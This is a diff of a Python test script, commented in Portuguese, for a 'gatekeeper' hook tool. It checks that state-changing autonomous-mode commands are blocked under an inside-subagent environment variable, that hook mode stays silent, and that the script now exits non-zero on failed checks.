+        with _ctx.redirect_stdout(buf):
+            qg._cli_dispatch(argv, inside=inside)
+    finally:
+        (qg._apply_autonomous, qg._validate_config) = saved
+    return chamadas, buf.getvalue()
+
+# Consulta continua funcionando sob a variavel: era exatamente o que saia mudo.
+_c, _o = _dispatch(["validate"], inside=True)
+chk("validate roda sob INSIDE=1", "ok" if ("validate", None) in _c else "fail", "ok")
+_c, _o = _dispatch(["autonomous", "status"], inside=True)
+chk("autonomous status roda sob INSIDE=1", "ok" if ("auto", "status") in _c else "fail", "ok")
+
+# Alteracao de estado e recusada — e recusada de verdade: a funcao que grava nunca e chamada.
+for _sub in ("on", "off", "enable", "disable"):
+    _c, _o = _dispatch(["autonomous", _sub], inside=True)
+    chk(f"autonomous {_sub} bloqueado sob INSIDE=1",
+        "ok" if not _c and "BLOQUEADO" in _o else "fail", "ok")
+# Sem a variavel, nada muda.
+_c, _o = _dispatch(["autonomous", "on"], inside=False)
+chk("autonomous on funciona normalmente sem a variavel",
+    "ok" if ("auto", "on") in _c else "fail", "ok")
+
+# A ORDEM em main(): o dispatch precisa vir antes da guarda, senao o comando sai mudo com
+# rc=0 — e `install.py` trata rc=0 como sucesso, entao anunciava "configuration validated"
+# sem ter validado nada.
+def _main_com(argv, inside):
+    chamadas = []
+    saved = (sys.argv, qg._validate_config, _os.environ.get("GATEKEEPER_INSIDE"))
+    sys.argv = argv
+    qg._validate_config = lambda: (chamadas.append("validate"), [])[1]
+    if inside:
+        _os.environ["GATEKEEPER_INSIDE"] = "1"
+    else:
+        _os.environ.pop("GATEKEEPER_INSIDE", None)
+    buf = _io.StringIO()
+    saiu = None
+    try:
+        with _ctx.redirect_stdout(buf):
+            try:
+                qg.main()
+            except SystemExit as e:
+                saiu = e.code
+    finally:
+        sys.argv = saved[0]
+        qg._validate_config = saved[1]
+        if saved[2] is None:
+            _os.environ.pop("GATEKEEPER_INSIDE", None)
+        else:
+            _os.environ["GATEKEEPER_INSIDE"] = saved[2]
+    return chamadas, buf.getvalue(), saiu
+
+_c, _o, _e = _main_com(["gatekeeper.py", "validate"], inside=True)
+chk("main: validate alcanca o dispatch sob INSIDE=1",
+    "ok" if "validate" in _c else "fail", "ok")
+chk("main: validate nao sai com codigo de erro", "ok" if _e in (None, 0) else f"fail({_e})", "ok")
+
+# Modo hook (sem argv) tem de CONTINUAR saindo mudo: e a anti-recursao, e ela nao pode
+# afrouxar. Sem isso, o subagente headless dispararia o hook contra si mesmo.
+_c, _o, _e = _main_com(["gatekeeper.py"], inside=True)
+chk("main: modo hook sob INSIDE=1 sai sem output", "ok" if _o == "" else "fail", "ok")
+chk("main: modo hook sob INSIDE=1 sai com 0", str(_e), "0")
+chk("main: modo hook sob INSIDE=1 nao le config", "ok" if not _c else "fail", "ok")
+
 # ── v8.2: comando 'gk status' (painel) ──
 print("\n── v8.2: gk status ──")
 chk("chat cmd 'gk status' reconhecido",
@@ -844,3 +1935,7 @@ qg._apply_floor(_FULL, "strict")
 qg._apply_autonomous(_FULL, "off")
 
 print(f"\n━━━ RESULTADO: {PASS} OK | {FAIL} FAIL ━━━\n")
+
+# Sem isto o script saia SEMPRE 0: o passo de CI passava verde mesmo com todos os
+# checks falhando, e nenhum numero reportado tinha forca de verificacao.
+raise SystemExit(1 if FAIL else 0)
